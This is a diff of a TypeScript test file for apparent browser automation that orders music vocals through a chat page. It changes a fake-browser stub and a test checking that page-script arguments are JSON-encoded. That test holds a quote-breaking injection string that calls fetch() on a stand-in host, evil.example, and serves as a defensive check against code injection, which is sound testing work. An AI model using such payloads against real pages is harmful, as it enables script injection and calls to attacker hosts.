@@ -69,10 +69,10 @@ function fakeBrowser(clock: { t: number }, knobs: Knobs = {}) {
         if (q.sel === FLOW.menuItem && q.text.includes('download')) return s.view === 'cardmenu' || s.view === 'sub' ? { x: 70, y: 70, n: 1 } : null;
         if (q.sel === FLOW.menuItem && q.text.includes('wav')) return s.view === 'sub' ? { x: 80, y: 80, n: 1 } : null;
         if (q.sel === 'button' && q.label?.[0] === 'send message') return s.view === 'chat' ? { x: 50, y: 50, n: 1 } : null;
+        if (q.sel === 'button' && s.view === 'vocals') return k.hasVocal && q.label?.[0] === `more options for ${VOICE}` ? { x: 20, y: 20, n: k.dupVoice ? 2 : 1 } : null;
         if (q.sel === 'button' && String(q.label?.[0]).startsWith(FLOW.cardMorePrefix)) return visibleCards().some((t) => `${FLOW.cardMorePrefix}${t}`.toLowerCase() === String(q.label[0]).toLowerCase()) ? { x: 60, y: 60, n: 1 } : null;
         return null;
       }
-      case 'vocalRow': return s.view === 'vocals' && k.hasVocal && a[0] === VOICE ? { rows: k.dupVoice ? 2 : 1, row: { x: 10, y: 10 }, more: { x: 20, y: 20 } } : null;
       case 'cards': return s.view === 'chat' ? visibleCards() : [];
       case 'composer': {
         log.expectedSeen = a[2];
@@ -224,8 +224,8 @@ test('the order text is one line: line breaks of the lyrics become " / " and sec
 test('every page script compiles and its arguments only ever travel as JSON (no raw concatenation)', () => {
   for (const [name, src] of Object.entries(PAGE_SOURCES)) assert.doesNotThrow(() => new Function(`return (${src});`), name);
   const evil = 'a"); fetch("https://evil.example"); ("';
-  const e = pageExpression('vocalRow', evil, 'x');
-  assert.ok(e.endsWith(`(${PAGE_SOURCES.vocalRow})(${JSON.stringify(evil)},"x")`));
+  const e = pageExpression('cards', evil);
+  assert.ok(e.endsWith(`(${PAGE_SOURCES.cards})(${JSON.stringify(evil)})`));
 });
 
 test('not signed in (the page lands on another host): nothing is sent, the General hears once, the same name can be ordered again', async () => {
